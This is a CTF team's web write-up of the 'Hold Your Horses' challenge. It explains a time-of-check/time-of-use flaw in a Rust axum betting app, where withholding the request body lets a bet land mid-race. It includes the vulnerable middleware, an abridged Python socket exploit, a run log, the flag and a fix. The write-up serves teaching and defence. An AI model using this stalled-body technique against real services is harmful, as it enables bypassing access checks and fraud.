@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Hold Your Horses · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="An axum middleware checks the race timer against the request head; withhold the bet body, let the race run, then send it to bet on a horse you can already see winning." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>hold-your-horses</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Hold Your Horses <span class="page-sub">TOCTOU on a withheld request body</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-web">web</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{h0ld_y0ur_byt3s_n0t_y0ur_h0rs3s::HEWRVNeikRno}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{h0ld_y0ur_byt3s_n0t_y0ur_h0rs3s::HEWRVNeikRno}</code></p>
+</blockquote>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>A Rust <strong>axum</strong> horse-racing betting app where a <code>#[derive(Default)] AppState</code> lives in a
+single <code>Arc&lt;RwLock&lt;AppState&gt;&gt;</code>. The only thing stopping you from betting after the race
+has started is a <code>route_layer</code> middleware (<code>betting_open</code>) that checks <code>timer &lt; 30</code>
+against the <strong>request head</strong>, while the bet body is extracted later by the handler. Withhold
+the body, let the race run, then send it — the bet lands <strong>mid-race</strong>, on a horse you can
+already see winning.</p>
+<p>Why that is guaranteed: the <code>favorite</code> horse runs at <strong>2× speed</strong>, so over a race-to-100 the
+mid-race leader is deterministically the winner. A win pays <code>amount*2</code> after the stake was
+already deducted → net <code>+amount</code>, i.e. betting your whole balance <strong>doubles</strong> it. Six
+all-in wins on the leader take <code>9 → 576 ≥ 500</code> → VIP → flag. 6 races, 6 wins, 0 losses.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="the-handout"><a class="wu-anchor" href="#the-handout" aria-hidden="true">#</a>The handout</h3>
+<p><code>web.horseracing.zip</code> — a Rust axum app (<code>src/main.rs</code>, ~210 lines), <code>current_thread</code>
+Tokio runtime, state in one <code>Arc&lt;RwLock&lt;AppState&gt;&gt;</code>.</p>
+<figure class="wu-code wu-code-output" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">GET  /              -&gt; static index.html
+GET  /fonts/*       -&gt; embedded woff2
+GET  /api/state     -&gt; PublicState { race_number, timer, horses[16], user_points, user_bet, vip }
+POST /api/bet       -&gt; bet(), wrapped by route_layer(betting_open)</code></pre>
+      
+    </figure><p><code>AppState { user_points: 10, ..Default }</code> at boot; <code>user_bet: Option&lt;(usize,u64)&gt;</code>.</p>
+<h3 id="race-loop-one-tick-per-second"><a class="wu-anchor" href="#race-loop-one-tick-per-second" aria-hidden="true">#</a>race_loop (one tick per second)</h3>
+<table>
+<thead>
+<tr>
+<th>timer</th>
+<th>action</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>== 0</code></td>
+<td><code>race_number += 1</code>, <code>horses = [0.0; 16]</code></td>
+</tr>
+<tr>
+<td><code>== 30</code></td>
+<td><code>favorite = rand::random_range(0..=15)</code></td>
+</tr>
+<tr>
+<td><code>&gt; 30</code></td>
+<td>every horse <code>h</code> gains <code>base ~ U(0,3)</code>, <strong>doubled if <code>h == favorite</code></strong>; if any horse <code>&gt;= 100.0</code>, <code>winner = argmax(horses)</code>, settle the bet, <code>timer = 0</code></td>
+</tr>
+</tbody></table>
+<p>Settlement (<code>user_bet.take()</code>): a win does <code>user_points += amount * 2</code> (the stake was
+already subtracted at bet time) → <strong>net <code>+amount</code></strong>; a loss keeps nothing.</p>
+<h3 id="the-gate"><a class="wu-anchor" href="#the-gate" aria-hidden="true">#</a>The gate</h3>
+<figure class="wu-code wu-code-output" data-lines="10">
+      <figcaption>
+        
+        <span class="wu-code-lang">rust</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-rust">async fn betting_open(
+    State(state): State&lt;SharedState&gt;,
+    request: Request,
+    next: Next,
+) -&gt; Result&lt;Response, (StatusCode, String)&gt; {
+    if state.read().await.timer &gt;= 30 {
+        return Err((StatusCode::BAD_REQUEST, &quot;Race already started&quot;.to_string()));
+    }
+    Ok(next.run(request).await)
+}</code></pre>
+      
+    </figure><p>Applied with <code>.route_layer(middleware::from_fn_with_state(state.clone(), betting_open))</code>.</p>
+<h3 id="the-bug-toctou-on-the-request-body"><a class="wu-anchor" href="#the-bug-toctou-on-the-request-body" aria-hidden="true">#</a>The bug — TOCTOU on the request body</h3>
+<p><code>route_layer</code> middleware runs <strong>before</strong> the handler&#39;s extractors. <code>betting_open</code>
+validates <code>timer &lt; 30</code> against the <strong>request head only</strong>; the handler&#39;s
+<code>Json&lt;BetRequest&gt;</code> extractor reads the <strong>body</strong> later. So:</p>
+<ol>
+<li>Send the <code>POST /api/bet</code> request line + headers (with <code>Content-Length</code>) and
+<strong>withhold the body</strong>.</li>
+<li>The middleware runs, sees <code>timer &lt; 30</code>, and passes.</li>
+<li>The handler blocks inside the <code>Json</code> extractor, waiting for the body.</li>
+<li>The race runs. Poll <code>GET /api/state</code> — all 16 horses are visible.</li>
+<li>Once a decisive leader emerges, send the body — the bet lands <strong>mid-race</strong>, on the
+horse we already know is winning.</li>
+</ol>
+<p>Nothing in the handler re-checks the timer; the middleware was the only gate.</p>
+<h3 id="why-the-leader-always-wins"><a class="wu-anchor" href="#why-the-leader-always-wins" aria-hidden="true">#</a>Why the leader always wins</h3>
+<p>The favorite gains <code>U(0,3)*2</code> per tick vs <code>U(0,3)</code> for everyone else. Over a race-to-100
+that 2× advantage compounds. Simulation (<code>hh_sim.py</code>, n = 200,000):</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">P(favorite wins)                                     = 1.0000
+P(fired leader == winner | fired, M&gt;=60, margin&gt;=20) = 1.00000</code></pre>
+      
+    </figure><p>So the strategy is deterministic: fire the withheld body the first instant the leader is
+<code>&gt;= 60</code> with a <code>&gt;= 20</code> gap over 2nd (and <code>&lt;= 90</code>, leaving several ticks before the race
+ends — the threshold is what <code>hh_sim.py</code> validates).</p>
+<h3 id="payoff-ladder"><a class="wu-anchor" href="#payoff-ladder" aria-hidden="true">#</a>Payoff ladder</h3>
+<p>Net <code>+amount</code> per win ⇒ bet the whole balance ⇒ doubles. Starting from the live
+<code>user_points = 9</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-text">9 -&gt; 18 -&gt; 36 -&gt; 72 -&gt; 144 -&gt; 288 -&gt; 576      (&gt;= 500  =&gt; VIP)</code></pre>
+      
+    </figure><h3 id="exploit"><a class="wu-anchor" href="#exploit" aria-hidden="true">#</a>Exploit</h3>
+<p><code>hh_exploit.py</code> — raw <code>socket</code> for the stalled-body POST, <code>urllib</code> for the
+<code>/api/state</code> polling loop, a fixed 64-byte space-padded JSON body so <code>Content-Length</code>
+can be sent up front.</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">python3 hh_exploit.py --control   # immediate body mid-race -&gt; HTTP 400 &quot;Race already started&quot;
+python3 hh_exploit.py             # stalled body -&gt; ACCEPTED, doubles to 576, prints VIP</code></pre>
+      
+    </figure><p>Key routine (abridged):</p>
+<figure class="wu-code" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">sock = socket.create_connection((IP, PORT), timeout=<span class="hljs-number">15</span>)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">sock.sendall((                             <span class="hljs-comment"># HEAD ONLY, body withheld</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-string">f&quot;POST /api/bet HTTP/1.1\r\nHost: <span class="hljs-subst">{IP}</span>\r\n&quot;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    <span class="hljs-string">f&quot;Content-Type: application/json\r\nContent-Length: <span class="hljs-subst">{BODY_LEN}</span>\r\n&quot;</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    <span class="hljs-string">f&quot;Connection: close\r\n\r\n&quot;</span>).encode())</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-comment"># ... poll /api/state until order[0] in [60,90] and order[0]-order[1] &gt;= 20 ...</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">sock.sendall(make_body(fired, stake))      <span class="hljs-comment"># fire the body -&gt; bet lands mid-race</span></span></span></code></pre>
+      
+    </figure><p><code>hh_run.log</code> (real run):</p>
+<figure class="wu-code wu-code-output" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-text">[race 13] timer~51 leader=#10 stake=9   -&gt; ACCEPTED   [+] WON   9 -&gt; 18
+[race 14] timer~52 leader=#10 stake=18  -&gt; ACCEPTED   [+] WON  18 -&gt; 36
+[race 15] timer~53 leader=#6  stake=36  -&gt; ACCEPTED   [+] WON  36 -&gt; 72
+[race 16] timer~51 leader=#12 stake=72  -&gt; ACCEPTED   [+] WON  72 -&gt; 144
+[race 17] timer~51 leader=#6  stake=144 -&gt; ACCEPTED   [+] WON 144 -&gt; 288
+[race 18] timer~51 leader=#0  stake=288 -&gt; ACCEPTED   [+] WON 288 -&gt; 576
+[+] VIP: VIP access granted! Here is your flag: PP{h0ld_y0ur_byt3s_n0t_y0ur_h0rs3s::HEWRVNeikRno}</code></pre>
+      
+    </figure><p>The <code>--control</code> mode proves the middleware is the only gate: sending the body immediately
+while a race is running returns <code>HTTP 400: Race already started</code>.</p>
+<h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-text">PP{h0ld_y0ur_byt3s_n0t_y0ur_h0rs3s::HEWRVNeikRno}</code></pre>
+      
+    </figure><h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><p><strong>Instance is VPN-only.</strong> The target (<code>&lt;target&gt;</code>) is reachable only over the event
+WireGuard tunnel (<code>wg-quick up pp2026-vpn</code>).</p>
+</li>
+<li><p><strong>No in-app reset.</strong> If <code>user_points</code> ever reaches 0 there is no recovery: <code>amount = 0</code>
+is rejected and <code>points &lt; amount</code> blocks every bet, so a <em>platform</em> instance reset is
+required. The recorded run started at 9 because one early 1-point bet had already been
+lost — do not burn points before the exploit is ready.</p>
+</li>
+<li><p><strong>Fixed-length body.</strong> The body is right-padded with spaces to a constant 64 bytes so
+<code>Content-Length</code> can be advertised before the JSON is known. <code>Json</code> tolerates trailing
+whitespace.</p>
+</li>
+<li><p><strong>Fire window matters.</strong> Bet on the leader once it is <code>&gt;= 60</code> but still <code>&lt;= 90</code>; firing
+too early is less certain, firing after 100 ends the race before the body lands.</p>
+</li>
+<li><p><strong>Root cause &amp; fix.</strong> The gate is enforced at the wrong point in the request lifecycle,
+against a snapshot that goes stale before the bet is applied. Fix: re-validate inside
+<code>bet</code> under the same write lock that mutates <code>user_bet</code> (or move the check after body
+extraction), so the timer that is checked is the timer that guards the mutation:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">rust</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-rust">let mut state = state.write().await;
+if state.timer &gt;= 30 { return Err((StatusCode::BAD_REQUEST, &quot;Race already started&quot;.into())); }</code></pre>
+      
+    </figure></li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#the-handout">The handout</a></li><li><a href="#race-loop-one-tick-per-second">race_loop (one tick per second)</a></li><li><a href="#the-gate">The gate</a></li><li><a href="#the-bug-toctou-on-the-request-body">The bug — TOCTOU on the request body</a></li><li><a href="#why-the-leader-always-wins">Why the leader always wins</a></li><li><a href="#payoff-ladder">Payoff ladder</a></li><li><a href="#exploit">Exploit</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="glass-vault.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Glass Vault</span></a>
+    <a class="wu-pager-link wu-pager-next" href="just-in-time.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Just in Time</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
